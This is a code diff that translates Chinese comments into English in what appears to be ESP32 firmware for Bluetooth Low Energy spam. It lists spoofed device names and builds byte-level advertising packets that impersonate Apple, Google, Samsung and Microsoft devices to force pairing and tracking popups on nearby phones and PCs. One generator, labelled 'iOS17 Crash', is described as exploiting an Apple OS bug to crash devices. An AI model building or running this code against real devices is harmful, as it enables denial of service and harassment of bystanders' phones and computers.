+  {"Audio-Technica ATH"},       // Classic Audio-Technica series
   
   // =====================================================
-  //  第三梯队：办公生产力设备（白领常用）
+  //  Tier 3: Office Productivity Devices (Common in offices)
   // =====================================================
-  {"Logitech MX Master"},       // 办公鼠标王者
-  {"Logitech MX Anywhere"},     // 便携办公鼠标（注意字数 20，刚好）
-  {"Logitech G Pro"},           // 游戏鼠标
-  {"Dell Premier Headset"},     // 戴尔商务耳机（19字符）
-  {"HP Elite Headset"},         // HP 商务耳机
-  {"Lenovo Earbuds"},  // 联想 ThinkPad 配套耳机
+  {"Logitech MX Master"},       // King of office mice
+  {"Logitech MX Anywhere"},     // Portable office mouse (20 chars, exact fit)
+  {"Logitech G Pro"},           // Gaming mouse
+  {"Dell Premier Headset"},     // Dell business headset (19 chars)
+  {"HP Elite Headset"},         // HP business headset
+  {"Lenovo Earbuds"},  // Lenovo ThinkPad companion earbuds
   
 
   // =====================================================
-  //  第四梯队：手机厂商生态产品（识别度高）
+  //  Tier 4: Smartphone Ecosystem Products (High recognition)
   // =====================================================
-  {"Galaxy Buds FE"},           // 三星用户群庞大
-  {"Galaxy Buds2 Pro"},         // 三星新旗舰（注意：17字符，合适）
-  {"Pixel Buds Pro"},           // 谷歌生态（14字符）
-  {"Nothing Ear 2"},            // 热门网红耳机（13字符）
-  {"OnePlus Buds Pro"},         // 一加用户群（注意：15字符）
-  {"Xiaomi Buds 4"},            // 小米用户群（12字符）
-  {"OPPO Enco X2"},             // OPPO 用户群（13字符）
+  {"Galaxy Buds FE"},           // Large Samsung user base
+  {"Galaxy Buds2 Pro"},         // Samsung flagship (17 chars, fits well)
+  {"Pixel Buds Pro"},           // Google ecosystem (14 chars)
+  {"Nothing Ear 2"},            // Popular trendy earbuds (13 chars)
+  {"OnePlus Buds Pro"},         // OnePlus user base (15 chars)
+  {"Xiaomi Buds 4"},            // Xiaomi user base (12 chars)
+  {"OPPO Enco X2"},             // OPPO user base (13 chars)
 
   // =====================================================
-  //  第五梯队：笔记本电脑常见蓝牙标识（超级逼真）
+  //  Tier 5: Common Laptop Bluetooth Names (Very realistic)
   // =====================================================
-  {"Samsung Galaxy Book"},      // 三星笔记本
-  {"Dell XPS 15"},              // 戴尔 XPS 系列
-  {"HP Spectre x360"},          // 惠普高端本（注意 16 字符，合适）
-  {"Lenovo Yoga 9i"},           // 联想高端本（14字符）
-  {"Surface Laptop 5"},         // 微软自家笔记本（18字符）
-  {"MacBook Pro"},              // 苹果生态混入（12字符，但要注意 Windows 上显示这个名称能混淆视听）
+  {"Samsung Galaxy Book"},      // Samsung laptop
+  {"Dell XPS 15"},              // Dell XPS series
+  {"HP Spectre x360"},          // HP premium laptop (16 chars, fits well)
+  {"Lenovo Yoga 9i"},           // Lenovo premium laptop (14 chars)
+  {"Surface Laptop 5"},         // Microsoft's own laptop (18 chars)
+  {"MacBook Pro"},              // Apple ecosystem crossover (12 chars; showing this on Windows can be confusing)
 
   // =====================================================
-  //  第六梯队：游戏外设（极客标识）
+  //  Tier 6: Gaming Peripherals (Geek identifiers)
   // =====================================================
-  {"Razer BlackShark"},         // 雷蛇游戏耳机（16字符）
-  {"SteelSeries Arctis"},       // 赛睿游戏耳机（注意 19 字符，合适）
-  {"Corsair HS80"},             // 海盗船游戏耳机（13字符）
-  {"Logitech G735"},            // 罗技游戏耳机（13字符）
+  {"Razer BlackShark"},         // Razer gaming headset (16 chars)
+  {"SteelSeries Arctis"},       // SteelSeries gaming headset (19 chars, fits well)
+  {"Corsair HS80"},             // Corsair gaming headset (13 chars)
+  {"Logitech G735"},            // Logitech gaming headset (13 chars)
   {"Device 1"},
   {"Device 2"},
   {"Device 3"},
@@ -705,16 +705,16 @@ const SwiftPairDevice SWIFT_PAIR_DEVICES[] = {
 };
 const int NUM_SWIFT_PAIR_DEVICES = sizeof(SWIFT_PAIR_DEVICES) / sizeof(SWIFT_PAIR_DEVICES[0]);
 
-// ==================== 苹果BLE广播包生成器 ====================
-// 根据设备类型生成 Apple Audio 或 Apple Setup 广播包
-// Apple Audio (31字节): 用于 AirPods/Beats 等音频设备
-// Apple Setup (23字节): 用于 AppleTV/iPhone/ HomePod 等设置设备
+// ==================== Apple BLE Packet Generator ====================
+// Generates Apple Audio or Apple Setup advertising packets based on device type
+// Apple Audio (31 bytes): for AirPods/Beats and other audio devices
+// Apple Setup (23 bytes): for AppleTV/iPhone/HomePod and other setup devices
 void generatePacket(const AppleDevice& device, uint8_t* buffer, size_t& outLength) {
-  const uint8_t s = device.bodySeed;       // 体部数据种子，用于生成唯一标识
+  const uint8_t s = device.bodySeed;       // Body data seed, used to generate a unique identifier
   const bool isAudio = (device.type == APPLE_AUDIO);
 
   if (isAudio) {
-    // ========== Apple Audio 广播包（31字节） ==========
+    // ========== Apple Audio Packet (31 bytes) ==========
     outLength = APPLE_AUDIO_PACKET_LEN;
     buffer[0] = 0x1E;
     buffer[1] = 0xFF;
@@ -742,7 +742,7 @@ void generatePacket(const AppleDevice& device, uint8_t* buffer, size_t& outLengt
       buffer[i] = (uint8_t)esp_random();
     }
   } else {
-    // ========== Apple Setup 广播包（23字节） ==========
+    // ========== Apple Setup Packet (23 bytes) ==========
     outLength = APPLE_SETUP_PACKET_LEN;
     buffer[0]  = 0x16;
     buffer[1]  = 0xFF;
@@ -756,7 +756,7 @@ void generatePacket(const AppleDevice& device, uint8_t* buffer, size_t& outLengt
     buffer[9]  = 0x00;
     buffer[10] = 0x0F;
     buffer[11] = 0x05;
-    // 根据 modelId 动态设置 flag（参照 Android 原版逻辑）
+    // Dynamically set flag based on modelId (referencing Android original logic)
     uint8_t flag = 0xC0;
     if (device.modelId == 0x20) {
       flag = (esp_random() & 0x01) ? 0xBF : 0xC0;
@@ -780,40 +780,40 @@ void generatePacket(const AppleDevice& device, uint8_t* buffer, size_t& outLengt
   }
 }
 
-// ==================== Google Fast Pair 广播包生成器 ====================
-// Google Fast Pair 协议广播包（7字节），用于 Android 设备的快速配对
-// 包结构: Service Data AD Structure (UUID = 0xFE2C, data = 3字节 Model ID)
+// ==================== Google Fast Pair Packet Generator ====================
+// Google Fast Pair protocol packet (7 bytes), used for Android quick pairing
+// Packet structure: Service Data AD Structure (UUID = 0xFE2C, data = 3-byte Model ID)
 void generateFastPairPacket(const FastPairDevice& device, uint8_t* buffer, size_t& outLength) {
-  buffer[0] = 0x05;                    // Length: 5字节数据（不含长度和类型）
+  buffer[0] = 0x05;                    // Length: 5 bytes of data (excluding length and type)
   buffer[1] = 0x16;                    // Type: Service Data - 16-bit UUID
-  buffer[2] = FP_SERVICE_UUID_1;      // Fast Pair UUID 低字节 (0x2C)
-  buffer[3] = FP_SERVICE_UUID_2;      // Fast Pair UUID 高字节 (0xFE)
-  buffer[4] = device.modelId[0];      // modelId 字节1
-  buffer[5] = device.modelId[1];      // modelId 字节2
-  buffer[6] = device.modelId[2];      // modelId 字节3
+  buffer[2] = FP_SERVICE_UUID_1;      // Fast Pair UUID low byte (0x2C)
+  buffer[3] = FP_SERVICE_UUID_2;      // Fast Pair UUID high byte (0xFE)
+  buffer[4] = device.modelId[0];      // modelId byte 1
+  buffer[5] = device.modelId[1];      // modelId byte 2
+  buffer[6] = device.modelId[2];      // modelId byte 3
   outLength = FAST_PAIR_PACKET_LEN;
 }
 
-// ==================== 用户自定义设备广播包生成器 ====================
-// 复用 AppleDevice 的生成逻辑，方便用户添加自定义设备
+// ==================== Custom Device Packet Generator ====================
+// Reuses AppleDevice generation logic to make it easy for users to add custom devices
 void generateCustomPacket(const CustomDevice& device, uint8_t* buffer, size_t& outLength) {
   generatePacket(device, buffer, outLength);
 }
 
-// ==================== Apple Continuity Action Modal 广播包生成器 ====================
-// Action Modal 协议广播包（11字节），模拟NFC扫描效果，触发系统级弹窗
+// ==================== Apple Continuity Action Modal Packet Generator ====================
+// Action Modal protocol packet (11 bytes), simulates NFC scan to trigger system popups
 void generateAppleActionModalPacket(const AppleActionModalDevice& device, uint8_t* buffer, size_t& outLength) {
   outLength = APPLE_ACTION_MODAL_LEN;
-  buffer[0] = 0x09;                    // Length: 9字节厂商数据
-  buffer[1] = 0xFF;                    // Type: 厂商特定数据
-  buffer[2] = APPLE_MANU_ID_LOW;       // Company ID 低字节 (0x4C)
-  buffer[3] = APPLE_MANU_ID_HIGH;      // Company ID 高字节 (0x00)
-  buffer[4] = 0x0F;                    // Apple 子类型: Action Modal
-  buffer[5] = 0x05;                    // Apple 长度: 5字节
+  buffer[0] = 0x09;                    // Length: 9 bytes manufacturer data
+  buffer[1] = 0xFF;                    // Type: Manufacturer Specific Data
+  buffer[2] = APPLE_MANU_ID_LOW;       // Company ID low byte (0x4C)
+  buffer[3] = APPLE_MANU_ID_HIGH;      // Company ID high byte (0x00)
+  buffer[4] = 0x0F;                    // Apple subtype: Action Modal
+  buffer[5] = 0x05;                    // Apple length: 5 bytes
   
   uint8_t action = device.actionId[0];
   uint8_t flag = 0xC0;
-  // 根据 actionId 动态调整 flag（模拟真实设备行为）
+  // Dynamically adjust flag based on actionId (simulates real device behavior)
   if (action == 0x20 && (esp_random() & 0x01)) {
     flag = 0xBF;
   } else if (action == 0x09 && (esp_random() & 0x01)) {
@@ -821,64 +821,64 @@ void generateAppleActionModalPacket(const AppleActionModalDevice& device, uint8_
   } else if (action == 0x21) {
     flag = 0x40;
   }
-  buffer[6] = flag;                    // Flag 字节
-  buffer[7] = action;                  // Action ID（决定弹窗内容）
-  // 剩余字节填充随机数据
+  buffer[6] = flag;                    // Flag byte
+  buffer[7] = action;                  // Action ID (determines popup content)
+  // Fill remaining bytes with random data
   buffer[8] = (uint8_t)esp_random();
   buffer[9] = (uint8_t)esp_random();
   buffer[10] = (uint8_t)esp_random();
 }
 
-// ==================== Apple Continuity iOS17 Crash 广播包生成器 ====================
-// iOS17 Crash 协议广播包（18字节），利用苹果系统漏洞导致设备崩溃
-// 包格式与 Action Modal 类似，但增加了额外的 payload 数据触发漏洞
+// ==================== Apple Continuity iOS17 Crash Packet Generator ====================
+// iOS17 Crash protocol packet (18 bytes), exploits an Apple OS bug causing device crash
+// Format is similar to Action Modal, with extra payload data to trigger the bug
 void generateAppleIos17CrashPacket(const AppleIos17CrashDevice& device, uint8_t* buffer, size_t& outLength) {
   outLength = APPLE_IOS17_CRASH_LEN;
-  buffer[0] = 0x0C;                    // Length: 12字节厂商数据
-  buffer[1] = 0xFF;                    // Type: 厂商特定数据
-  buffer[2] = APPLE_MANU_ID_LOW;       // Company ID 低字节 (0x4C)
-  buffer[3] = APPLE_MANU_ID_HIGH;      // Company ID 高字节 (0x00)
-  buffer[4] = 0x0F;                    // Apple 子类型: Action Modal
-  buffer[5] = 0x05;                    // Apple 长度: 5字节
+  buffer[0] = 0x0C;                    // Length: 12 bytes manufacturer data
+  buffer[1] = 0xFF;                    // Type: Manufacturer Specific Data
+  buffer[2] = APPLE_MANU_ID_LOW;       // Company ID low byte (0x4C)
+  buffer[3] = APPLE_MANU_ID_HIGH;      // Company ID high byte (0x00)
+  buffer[4] = 0x0F;                    // Apple subtype: Action Modal
+  buffer[5] = 0x05;                    // Apple length: 5 bytes
   
   uint8_t action = device.actionId[0];
   uint8_t flag = 0xC0;
-  // 根据 actionId 动态调整 flag
+  // Dynamically adjust flag based on actionId
   if (action == 0x20 && (esp_random() & 0x01)) {
     flag = 0xBF;
   } else if (action == 0x09 && (esp_random() & 0x01)) {
     flag = 0x40;
   }
-  buffer[6] = flag;                    // Flag 字节
+  buffer[6] = flag;                    // Flag byte
   buffer[7] = action;                  // Action ID
-  // 填充随机数据和漏洞触发 payload
+  // Fill random data and exploit trigger payload
   buffer[8] = (uint8_t)esp_random();
   buffer[9] = (uint8_t)esp_random();
   buffer[10] = (uint8_t)esp_random();
   buffer[11] = 0x00;
   buffer[12] = 0x00;
-  buffer[13] = 0x10;                   // 漏洞触发字节
+  buffer[13] = 0x10;                   // Exploit trigger byte
   buffer[14] = (uint8_t)esp_random();
   buffer[15] = (uint8_t)esp_random();
   buffer[16] = (uint8_t)esp_random();
 }
 
-// ==================== Apple Airtag 广播包生成器 ====================
-// Airtag 协议广播包（31字节），触发 iPhone 的"查找"弹窗
+// ==================== Apple Airtag Packet Generator ====================
+// Airtag protocol packet (31 bytes), triggers the iPhone "Find My" popup
 void generateAppleAirtagPacket(const AppleAirtagDevice& device, uint8_t* buffer, size_t& outLength) {
   outLength = APPLE_AIRTAG_PACKET_LEN;
-  buffer[0] = 0x1E;                    // Length: 30字节厂商数据
-  buffer[1] = 0xFF;                    // Type: 厂商特定数据
-  buffer[2] = APPLE_MANU_ID_LOW;       // Company ID 低字节 (0x4C)
-  buffer[3] = APPLE_MANU_ID_HIGH;      // Company ID 高字节 (0x00)
-  buffer[4] = 0x07;                    // Apple 子类型: Audio (与Airtag共用)
-  buffer[5] = 0x19;                    // Apple 长度: 25字节
+  buffer[0] = 0x1E;                    // Length: 30 bytes manufacturer data
+  buffer[1] = 0xFF;                    // Type: Manufacturer Specific Data
+  buffer[2] = APPLE_MANU_ID_LOW;       // Company ID low byte (0x4C)
+  buffer[3] = APPLE_MANU_ID_HIGH;      // Company ID high byte (0x00)
+  buffer[4] = 0x07;                    // Apple subtype: Audio (shared with Airtag)
+  buffer[5] = 0x19;                    // Apple length: 25 bytes
   buffer[6] = 0x05;                    // Prefix: AIRTAG
-  buffer[7] = device.modelId[0];      // 设备型号 ID 字节1
-  buffer[8] = device.modelId[1];      // 设备型号 ID 字节2
-  buffer[9] = 0x55;                    // Status 字节（必须为0x55才能触发查找弹窗）
+  buffer[7] = device.modelId[0];      // Device model ID byte 1
+  buffer[8] = device.modelId[1];      // Device model ID byte 2
+  buffer[9] = 0x55;                    // Status byte (must be 0x55 to trigger Find My popup)
   
-  // 随机生成电量信息（模拟真实 Airtag）
+  // Randomly generate battery info (simulating a real Airtag)
   uint8_t batteryLevel = ((esp_random() % 10) << 4) | (esp_random() % 10);
   buffer[10] = batteryLevel;
   
@@ -888,67 +888,67 @@ void generateAppleAirtagPacket(const AppleAirtagDevice& device, uint8_t* buffer,
   uint8_t lidCounter = esp_random() % 256;
   buffer[12] = lidCounter;
   
-  buffer[13] = device.modelId[2];      // 颜色值
-  buffer[14] = 0x00;                    // 固定字节
+  buffer[13] = device.modelId[2];      // Color value
+  buffer[14] = 0x00;                    // Fixed byte
   
-  // 剩余字节填充随机数据（16字节）
+  // Fill remaining bytes with random data (16 bytes)
   for (size_t i = 15; i < APPLE_AIRTAG_PACKET_LEN; i++) {
     buffer[i] = (uint8_t)esp_random();
   }
 }
 
-// ==================== Apple Not Your Device 广播包生成器 ====================
-// Not Your Device 协议广播包（31字节），触发 iPhone 的"这不是你的设备"弹窗
-// 用于追踪未知设备，包含颜色信息（通过 modelId 和 bodySeed 区分）
+// ==================== Apple Not Your Device Packet Generator ====================
+// Not Your Device protocol packet (31 bytes), triggers the iPhone "Not Your Device" popup
+// Used for unknown device tracking alerts, includes color info (distinguished via modelId and bodySeed)
 void generateAppleNotYourDevicePacket(const AppleNotYourDevice& device, uint8_t* buffer, size_t& outLength) {
   outLength = APPLE_NOT_YOUR_DEVICE_LEN;
-  buffer[0] = 0x1E;                    // Length: 30字节厂商数据
-  buffer[1] = 0xFF;                    // Type: 厂商特定数据
-  buffer[2] = APPLE_MANU_ID_LOW;       // Company ID 低字节 (0x4C)
-  buffer[3] = APPLE_MANU_ID_HIGH;      // Company ID 高字节 (0x00)
-  buffer[4] = 0x07;                    // Apple 子类型: Audio
-  buffer[5] = 0x19;                    // Apple 长度: 25字节
+  buffer[0] = 0x1E;                    // Length: 30 bytes manufacturer data
+  buffer[1] = 0xFF;                    // Type: Manufacturer Specific Data
+  buffer[2] = APPLE_MANU_ID_LOW;       // Company ID low byte (0x4C)
+  buffer[3] = APPLE_MANU_ID_HIGH;      // Company ID high byte (0x00)
+  buffer[4] = 0x07;                    // Apple subtype: Audio
+  buffer[5] = 0x19;                    // Apple length: 25 bytes
   buffer[6] = 0x01;                    // Prefix: NOT YOUR DEVICE
-  buffer[7] = device.modelId[0];      // 设备型号 ID 字节1（含颜色信息）
-  buffer[8] = device.modelId[1];      // 设备型号 ID 字节2
-  buffer[9] = 0x55;                    // Status 字节
-  // 随机生成电量信息（完全随机化，更接近真实设备行为）
+  buffer[7] = device.modelId[0];      // Device model ID byte 1 (with color info)
+  buffer[8] = device.modelId[1];      // Device model ID byte 2
+  buffer[9] = 0x55;                    // Status byte
+  // Randomly generate battery info (fully randomized to closely mimic real device behavior)
   buffer[10] = ((esp_random() % 10) << 4) | (esp_random() % 10);
   buffer[11] = ((esp_random() % 8) << 4) | (esp_random() % 10);
   buffer[12] = (uint8_t)esp_random();     // lidOpenCounter
-  buffer[13] = device.modelId[2];      // 颜色值
-  buffer[14] = 0x00;                    // 固定字节
-  // 剩余字节填充随机数据（16字节）
+  buffer[13] = device.modelId[2];      // Color value
+  buffer[14] = 0x00;                    // Fixed byte
+  // Fill remaining bytes with random data (16 bytes)
   for (size_t i = 15; i < APPLE_NOT_YOUR_DEVICE_LEN; i++) {
     buffer[i] = (uint8_t)esp_random();
   }
 }
 
-// ==================== Samsung Easy Setup Buds 广播包生成器 ====================
-// Samsung Easy Setup 协议广播包（30字节），用于三星蓝牙耳机的快速配对弹窗
+// ==================== Samsung Easy Setup Buds Packet Generator ====================
+// Samsung Easy Setup protocol packet (30 bytes), for Samsung earbuds quick pairing popup
 void generateSamsungBudsPacket(const SamsungBudsDevice& device, uint8_t* buffer, size_t& outLength) {
   outLength = SAMSUNG_BUDS_PACKET_LEN;
-  buffer[0] = 0x1D;                    // Length: 29字节厂商数据
-  buffer[1] = 0xFF;                    // Type: 厂商特定数据
-  buffer[2] = SAMSUNG_MANU_ID_LOW;     // Company ID 低字节 (0x75)
-  buffer[3] = SAMSUNG_MANU_ID_HIGH;    // Company ID 高字节 (0x00)
-  buffer[4] = 0x42;                    // Samsung 子类型: Easy Setup
+  buffer[0] = 0x1D;                    // Length: 29 bytes manufacturer data
+  buffer[1] = 0xFF;                    // Type: Manufacturer Specific Data
+  buffer[2] = SAMSUNG_MANU_ID_LOW;     // Company ID low byte (0x75)
+  buffer[3] = SAMSUNG_MANU_ID_HIGH;    // Company ID high byte (0x00)
+  buffer[4] = 0x42;                    // Samsung subtype: Easy Setup
   buffer[5] = 0x09;                    // Length
   buffer[6] = 0x81;                    // Flags
   buffer[7] = 0x02;                    // Device Type: Buds
   buffer[8] = 0x14;                    // Version
   buffer[9] = 0x15;                    // Subversion
-  buffer[10] = 0x03;                   // modelId 长度
+  buffer[10] = 0x03;                   // modelId length
   buffer[11] = 0x21;                   // Data Type
   buffer[12] = 0x01;                   // Payload Type
   buffer[13] = 0x09;                   // Name Length
-  buffer[14] = device.modelId[0];      // modelId 字节1
-  buffer[15] = device.modelId[1];      // modelId 字节2
+  buffer[14] = device.modelId[0];      // modelId byte 1
+  buffer[15] = device.modelId[1];      // modelId byte 2
   buffer[16] = 0x01;                   // Reserved
-  buffer[17] = device.modelId[2];      // modelId 字节3
+  buffer[17] = device.modelId[2];      // modelId byte 3
   buffer[18] = 0x06;                   // Data Length
   buffer[19] = 0x3C;                   // UUID Length
-  // 随机填充数据
+  // Random padding data
   buffer[20] = (uint8_t)esp_random();
   buffer[21] = (uint8_t)esp_random();
   buffer[22] = 0x00;
@@ -961,15 +961,15 @@ void generateSamsungBudsPacket(const SamsungBudsDevice& device, uint8_t* buffer,
   buffer[29] = 0xFF;
 }
 
-// ==================== Samsung Easy Setup Watch 广播包生成器 ====================
-// Samsung Easy Setup 协议广播包（15字节），用于三星手表的快速配对弹窗
+// ==================== Samsung Easy Setup Watch Packet Generator ====================
+// Samsung Easy Setup protocol packet (15 bytes), for Samsung watch quick pairing popup
 void generateSamsungWatchPacket(const SamsungWatchDevice& device, uint8_t* buffer, size_t& outLength) {
   outLength = SAMSUNG_WATCH_PACKET_LEN;
-  buffer[0] = 0x0B;                    // Length: 11字节厂商数据
-  buffer[1] = 0xFF;                    // Type: 厂商特定数据
-  buffer[2] = SAMSUNG_MANU_ID_LOW;     // Company ID 低字节 (0x75)
-  buffer[3] = SAMSUNG_MANU_ID_HIGH;    // Company ID 高字节 (0x00)
-  buffer[4] = 0x01;                    // Samsung 子类型
+  buffer[0] = 0x0B;                    // Length: 11 bytes manufacturer data
+  buffer[1] = 0xFF;                    // Type: Manufacturer Specific Data
+  buffer[2] = SAMSUNG_MANU_ID_LOW;     // Company ID low byte (0x75)
+  buffer[3] = SAMSUNG_MANU_ID_HIGH;    // Company ID high byte (0x00)
+  buffer[4] = 0x01;                    // Samsung subtype
   buffer[5] = 0x00;                    // Reserved
   buffer[6] = 0x02;                    // Device Type: Watch
   buffer[7] = 0x00;                    // Reserved
@@ -982,15 +982,15 @@ void generateSamsungWatchPacket(const SamsungWatchDevice& device, uint8_t* buffe
   buffer[14] = device.modelId[0];      // modelId
 }
 
-// ==================== Lovespouse 广播包生成器 ====================
-// Lovespouse 协议广播包（25字节），用于蓝牙音箱的播放控制指令
+// ==================== Lovespouse Packet Generator ====================
+// Lovespouse protocol packet (25 bytes), for Bluetooth speaker playback control commands
 void generateLovespousePacket(const LovespouseDevice& device, uint8_t* buffer, size_t& outLength) {
   outLength = LOVESPOUSE_PACKET_LEN;
-  buffer[0] = 0x18;                    // Length: 24字节厂商数据
-  buffer[1] = 0xFF;                    // Type: 厂商特定数据
-  buffer[2] = LOVESPOUSE_MANU_ID_LOW; // Company ID 低字节 (0x6D)
-  buffer[3] = LOVESPOUSE_MANU_ID_HIGH;// Company ID 高字节 (0x00)
-  // 固定协议头部（FF FF 00 6D...，与 Kotlin 参考代码一致）
+  buffer[0] = 0x18;                    // Length: 24 bytes manufacturer data
+  buffer[1] = 0xFF;                    // Type: Manufacturer Specific Data
+  buffer[2] = LOVESPOUSE_MANU_ID_LOW; // Company ID low byte (0x6D)
+  buffer[3] = LOVESPOUSE_MANU_ID_HIGH;// Company ID high byte (0x00)
+  // Fixed protocol header (FF FF 00 6D..., matching Kotlin reference code)
   buffer[4] = 0xFF;
   buffer[5] = 0xFF;
   buffer[6] = 0x00;
@@ -1002,40 +1002,40 @@ void generateLovespousePacket(const LovespouseDevice& device, uint8_t* buffer, s
   buffer[12] = 0xFE;
   buffer[13] = 0x42;
   buffer[14] = 0x7C;
-  // 指令ID（决定播放内容）
+  // Command ID (determines playback content)
   buffer[15] = device.commandId[0];
   buffer[16] = device.commandId[1];
   buffer[17] = device.commandId[2];
-  // 固定协议尾部
+  // Fixed protocol trailer
   buffer[18] = 0x03;
   buffer[19] = 0x03;
   buffer[20] = 0x8F;
   buffer[21] = 0xAE;
-  // 剩余字节填充随机数据
+  // Fill remaining bytes with random data
   for (size_t i = 22; i < LOVESPOUSE_PACKET_LEN; i++) {
     buffer[i] = (uint8_t)esp_random();
   }
 }
 
-// ==================== Microsoft Swift Pair 广播包生成器 ====================
-// Microsoft Swift Pair 协议广播包（变长），用于 Windows 设备的快速配对
-// 包长度取决于设备名称长度，最大约 30 字节
+// ==================== Microsoft Swift Pair Packet Generator ====================
+// Microsoft Swift Pair protocol packet (variable length), for Windows quick pairing
+// Packet length depends on device name length, max ~30 bytes
 void generateSwiftPairPacket(const SwiftPairDevice& device, uint8_t* buffer, size_t& outLength) {
   size_t nameLen = strlen(device.name);
-  const size_t maxNameLen = 20;          // 设备名称最大长度限制
-  if (nameLen > maxNameLen) nameLen = maxNameLen;  // 长度截断保护
-  size_t payloadLen = 2 + 3 + nameLen;  // 厂商ID(2) + 头部(3) + 名称
-  outLength = 1 + payloadLen;           // Length字节 + payload
+  const size_t maxNameLen = 20;          // Maximum device name length limit
+  if (nameLen > maxNameLen) nameLen = maxNameLen;  // Truncation protection
+  size_t payloadLen = 2 + 3 + nameLen;  // Company ID (2) + Header (3) + Name
+  outLength = 1 + payloadLen;           // Length byte + payload
   
   buffer[0] = (uint8_t)payloadLen;       // Length
-  buffer[1] = 0xFF;                      // Type: 厂商特定数据
-  buffer[2] = MICROSOFT_MANU_ID_LOW;     // Company ID 低字节
-  buffer[3] = MICROSOFT_MANU_ID_HIGH;    // Company ID 高字节
-  buffer[4] = 0x03;                      // Swift Pair 子类型
+  buffer[1] = 0xFF;                      // Type: Manufacturer Specific Data
+  buffer[2] = MICROSOFT_MANU_ID_LOW;     // Company ID low byte
+  buffer[3] = MICROSOFT_MANU_ID_HIGH;    // Company ID high byte
+  buffer[4] = 0x03;                      // Swift Pair subtype
   buffer[5] = 0x00;                      // Version
   buffer[6] = 0x80;                      // Flags
   
-  // 填充设备名称
+  // Populate device name
   for (size_t i = 0; i < nameLen; i++) {
     buffer[7 + i] = device.name[i];
   }
